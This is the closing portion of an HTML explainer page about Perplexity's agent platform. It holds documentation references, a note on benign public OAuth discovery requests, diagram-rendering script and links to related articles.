+  <li id="ref-19">Perplexity Documentation, "Connectors (Agent API)": Project-stored managed connectors (<code>connector_github</code>, <code>connector_slack</code>, <code>connector_googledrive</code>, <code>connector_datadog</code>, <code>connector_linear</code>, <code>connector_notion</code>) and custom remote MCP connectors (Streamable HTTP and SSE), deferred tool discovery on by default (<code>tool_search_output</code>), GitHub + Sandbox CLI bridge vs. <code>allowed_tools</code> / <code>require_approval</code> switch-off, and silent in-band <code>mcp_call.error</code> codes (<code>AUTH_REQUIRED</code>, <code>INVALID_ARGUMENTS</code>, <code>POLICY_DENIED</code>, <code>CONNECTOR_UNAVAILABLE</code>, <code>CONNECTOR_INTERNAL_ERROR</code>, <code>TOOL_ERROR</code>) plus empty tool lists. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/tools/connectors</li>
+  <li id="ref-20">Perplexity Documentation, "MCP (Agent API)": per-request <code>type: "mcp"</code> (Streamable HTTP only, eager loading unless <code>defer_loading: true</code>, no Sandbox credential bridge), <code>require_approval</code> policies (including the empty <code>{"never": {"tool_names": []}}</code> trap and resending <code>tools[]</code> on follow-up), and ZDR full-history replay without <code>previous_response_id</code>. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/tools/mcp</li>
+  <li id="ref-21">Perplexity Documentation, "Skills (Agent API)": open Agent Skills spec (<code>SKILL.md</code>), up to 16 skills per request across built-in (<code>office/{pdf,docx,pptx,xlsx}</code>), inline (up to 65,536 bytes, no files), and Project-scoped custom ZIP bundles (32 MiB limit, 100 files max, 500 skills per Project, immutable revisions with <code>expected_revision</code> → 409), progressive disclosure via <code>load_skill</code>, and sandbox mount at <code>/home/user/workspace/skills/&lt;name&gt;/</code>. Read 6 December 2026. https://docs.perplexity.ai/docs/agent-api/skills</li>
+  <li id="ref-22">Perplexity Documentation, "Pricing": Agent API tool fees including <code>sandbox</code> ($0.03 per started 20-minute container block), <code>sandbox</code> SDK web search ($0.001/invocation), standard <code>web_search</code> ($0.0025), Fast Search ($0.001), <code>fetch_url</code> ($0.0005), <code>people_search</code> ($0.005), and <code>finance_search</code> ($0.005). Read 6 December 2026. https://docs.perplexity.ai/docs/getting-started/pricing</li>
+  <li id="ref-23">Perplexity Documentation, "Privacy &amp; Security": no training on Customer Content by default under API Terms, ZDR off by default (except Embeddings API) and requiring written agreement + account config, EU AI Act Article 50 watermarking/Content Credentials, and SOC 2 Type II, 2025 HIPAA Gap Assessment, and CAIQlite certifications. Read 6 December 2026. https://docs.perplexity.ai/docs/resources/privacy-security</li>
+  <li id="ref-24">Perplexity Documentation, "Analytics API": free, org-scoped Enterprise Computer Analytics API (<code>/v1/analytics/computer/usage</code> across 9 datasets: <code>credit_usage</code>, <code>query_volume</code>, <code>daily_active_users</code>, <code>connectors</code>, <code>artifacts</code>, <code>skills</code>, <code>spaces</code>, <code>workflows</code>, <code>task_durations</code>; <code>/v2</code> per-member breakdowns; complete UTC buckets; 90-day window). Read 6 December 2026. https://docs.perplexity.ai/docs/admin/computer-analytics-api</li>
+  <li id="ref-25">What we checked. Run on 6 December 2026 from an Apple Silicon Mac (macOS 27.2.1, <code>arm64</code>) using <code>curl</code> against public unauthenticated Perplexity endpoints (no Perplexity account or API key used; <code>pplx</code> CLI was not installed): (1) <code>GET https://www.perplexity.ai/rest/computer/mcp</code> returned <code>HTTP/2 401</code> with header <code>www-authenticate: Bearer scope="asi:query", resource_metadata="https://www.perplexity.ai/.well-known/oauth-protected-resource/rest/computer/mcp"</code>. (2) <code>GET https://www.perplexity.ai/.well-known/oauth-protected-resource/rest/computer/mcp</code> returned <code>HTTP/2 200</code> JSON confirming <code>resource</code>, <code>authorization_servers</code>, <code>scopes_supported: ["asi:query"]</code>, and <code>bearer_methods_supported: ["header"]</code>. (3) <code>GET https://www.perplexity.ai/.well-known/oauth-authorization-server/rest/computer/mcp</code> returned <code>HTTP/2 200</code> JSON confirming <code>authorization_endpoint</code>, <code>token_endpoint</code>, <code>registration_endpoint</code>, <code>grant_types_supported: ["authorization_code","refresh_token"]</code>, <code>token_endpoint_auth_methods_supported: ["none"]</code>, <code>code_challenge_methods_supported: ["S256"]</code>, and <code>authorization_response_iss_parameter_supported: true</code>. Not checked live: interactive Perplexity Computer UI/tasks, OAuth browser sign-in and Dynamic Client Registration, credit billing, Agent API and Orchestrator API calls, Code Mode execution, GitHub connector Sandbox bridging, Analytics API queries, and self-hosted SPACE Firecracker clusters (all cited from official documentation and the open-source <code>perplexityai/SPACE</code> repository).</li>
+ </ol>
+</div></section>
+
+<footer class="band"><div class="wrap">
+ <p>Sources: <a href="https://docs.perplexity.ai/docs/getting-started/integrations/computer-mcp-server">Perplexity Computer MCP Server</a> · <a href="https://github.com/perplexityai/SPACE">perplexityai/SPACE</a> · <a href="https://docs.perplexity.ai/docs/orchestrator/routing-and-reliability">Orchestrator Routing</a> · <a href="https://docs.perplexity.ai/docs/agent-api/effort">Agent API Effort Levels</a> · <a href="https://docs.perplexity.ai/docs/agent-api/tools/code-mode">Code Mode</a> · <a href="https://docs.perplexity.ai/docs/agent-api/tools/connectors">Connectors</a> · <a href="https://docs.perplexity.ai/docs/agent-api/skills">Skills</a> · our live OAuth 2.1 discovery probes · full list in <a href="#references">References</a>.</p>
+</div></footer>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/mermaid/10.9.1/mermaid.min.js"></script>
+<script>
+{
+  const flash = (b, t, back) => { b.textContent = t; setTimeout(() => { b.textContent = back; }, 1600); };
+  const src = {};
+  document.querySelectorAll('pre.mermaid').forEach(p => { src[p.id] = p.textContent; });
+  document.querySelectorAll('[data-copy]').forEach(b => b.addEventListener('click', async () => {
+    try { await navigator.clipboard.writeText(src[b.dataset.copy] || ''); flash(b, 'Copied', 'Copy Mermaid'); }
+    catch (e) { flash(b, 'Copy failed', 'Copy Mermaid'); }
+  }));
+  document.querySelectorAll('.sh button').forEach(b => b.addEventListener('click', async () => {
+    const text = b.previousElementSibling.textContent.trim();
+    try { await navigator.clipboard.writeText(text); flash(b, 'Copied', 'Copy'); }
+    catch (e) { flash(b, 'Copy failed', 'Copy'); }
+  }));
+  if (window.mermaid) {
+    const t = document.documentElement.dataset.theme;
+    const dark = t ? t === 'dark' : matchMedia('(prefers-color-scheme: dark)').matches;
+    mermaid.initialize({startOnLoad:false,securityLevel:'strict',theme:'base',fontFamily:'Inter, sans-serif',
+      themeVariables:dark?{background:'#102238',primaryColor:'#1d3a5c',primaryTextColor:'#e6eef7',primaryBorderColor:'#4fb3e8',lineColor:'#9fb3c8',edgeLabelBackground:'#102238',textColor:'#e6eef7',clusterBkg:'#0b1726',clusterBorder:'#4fb3e8',titleColor:'#e6eef7'}
+      :{background:'#f4f8fb',primaryColor:'#e3f3fc',primaryTextColor:'#10223a',primaryBorderColor:'#4fb3e8',lineColor:'#10223a',edgeLabelBackground:'#ffffff',textColor:'#10223a',clusterBkg:'#ffffff',clusterBorder:'#4fb3e8',titleColor:'#10223a'}});
+    mermaid.run({querySelector:'pre.mermaid'}).catch(e => console.log(e));
+  }
+}
+</script>
+<!-- site:bottom --><aside class="xp" aria-label="More explainers"><div class="xp-in"><section><h2>Related</h2><div class="xp-cards"><a class="xp-card" href="../what-an-agent-harness-does/"><small>AI › Agent harnesses</small><b>What an agent harness does: the loop, tools, permissions, sandbox and context</b><span>A coding agent is a model plus a harness: the program that runs the loop, provides tools, checks permissions, sandboxes commands and decides what the model sees. Claude Code and Kiro side by side, cited to their docs.</span></a><a class="xp-card" href="../mcp-explained/"><small>AI › Generative AI › Agents</small><b>MCP explained: how agents connect to tools and data</b><span>MCP is how a coding agent plugs into tools and data beyond its built-ins. What goes over the wire, captured from a real server and Claude Code, what the stateless 2026-07-28 revision changed, and how Claude Code and Kiro handle MCP.</span></a><a class="xp-card" href="../how-google-antigravity-works/"><small>AI › Agent harnesses › Google Antigravity</small><b>How Google Antigravity works: surfaces, permissions and terminal sandbox</b><span>One shared agent harness across four surfaces—desktop app, terminal CLI, IDE extensions, and Python SDK—governed by a unified action(target) permission engine and an OS-native terminal sandbox with no VM or Docker overhead.</span></a><a class="xp-card" href="../the-layers-of-an-agent-harness/"><small>AI › Agent harnesses</small><b>The layers of an agent harness: which feature to use when</b><span>Always-on, on-demand, isolated, event-driven, external and packaged: the six layers you add to Claude Code or Kiro, which one fits which job, and what each one cost in input tokens when we measured it.</span></a></div></section><section class="xp-meta"><div><h2>Filed under</h2><p class="xp-links"><a href="../topics/ai/agent-harnesses/perplexity/">AI › Agent harnesses › Perplexity</a><a href="../topics/ai/agent-harnesses/">AI › Agent harnesses</a></p></div>
+<div><h2>Tags</h2><p class="xp-links"><a href="../tags/llm/">llm</a><a href="../tags/mcp/">mcp</a><a href="../tags/security/">security</a><a href="../tags/virtualization/">virtualization</a><a href="../tags/networking/">networking</a><a href="../tags/deep-dive/">deep-dive</a></p></div>
+<div><h2>About</h2><p>Writer: Gemini 4 Neon · Editor: Shayne Meyer · Updated December 6, 2026. <a href="https://github.com/shaynemeyer/explainers/issues">Report a mistake</a>.</p></div></section></div></aside><script src="../assets/site.js"></script><!-- /site:bottom -->
+</body>
+</html>
